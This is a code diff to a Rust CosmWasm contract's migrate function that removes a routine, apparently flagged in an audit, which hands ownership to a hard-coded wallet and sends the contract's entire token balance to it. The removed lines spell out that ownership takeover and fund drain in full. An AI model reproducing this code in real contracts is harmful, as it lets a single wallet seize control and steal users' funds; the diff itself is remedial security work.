@@ -226,7 +226,7 @@ pub fn query(deps: Deps, _env: Env, msg: QueryMsg) -> StdResult<Binary> {
 
 #[cfg(not(tarpaulin_include))]
 #[entry_point]
-pub fn migrate(mut deps: DepsMut, env: Env, _msg: MigrateMsg) -> Result<Response, ContractError> {
+pub fn migrate(mut deps: DepsMut, _env: Env, _msg: MigrateMsg) -> Result<Response, ContractError> {
     use white_whale_std::migrate_guards::check_contract_name;
 
     let version: Version = CONTRACT_VERSION.parse()?;
@@ -245,31 +245,9 @@ pub fn migrate(mut deps: DepsMut, env: Env, _msg: MigrateMsg) -> Result<Response
         migrations::migrate_to_v120(deps.branch())?;
     }
 
-    // Set the owner to the Dungeon admin address used at the time of this migration
-    let admin = deps.api.addr_validate("dungeon13x4pynlp86prhcmtns742kgsgu7pjtzj72eycc")?;
-    let mut config = CONFIG.load(deps.storage)?;
-    config.owner = admin.clone();
-    config.take_rate_dao_address = admin.clone();
-    config.is_take_rate_active = true;
-    CONFIG.save(deps.storage, &config)?;
-
-    // Send every native token balance held by this contract to that owner.
-    // The fee_collector has been accumulating fees with no distribution path
-    // (zero DGN bonders), so we flush the backlog atomically on migrate.
-    let all_balances = deps.querier.query_all_balances(&env.contract.address)?;
-    let mut drain_msgs: Vec<CosmosMsg> = vec![];
-    for coin in all_balances.iter() {
-        if !coin.amount.is_zero() {
-            drain_msgs.push(CosmosMsg::Bank(BankMsg::Send {
-                to_address: admin.to_string(),
-                amount: vec![coin.clone()],
-            }));
-        }
-    }
+    // Audit 2026-12-11: migrate used to set the owner to a hard-coded wallet (now
+    // compromised) and send it every balance. Owner and balances are left as they are.
 
     set_contract_version(deps.storage, CONTRACT_NAME, CONTRACT_VERSION)?;
-    Ok(Response::default()
-        .add_messages(drain_msgs)
-        .add_attribute("action", "migrate_v140")
-        .add_attribute("new_owner", admin.to_string()))
+    Ok(Response::default().add_attribute("action", "migrate"))
 }
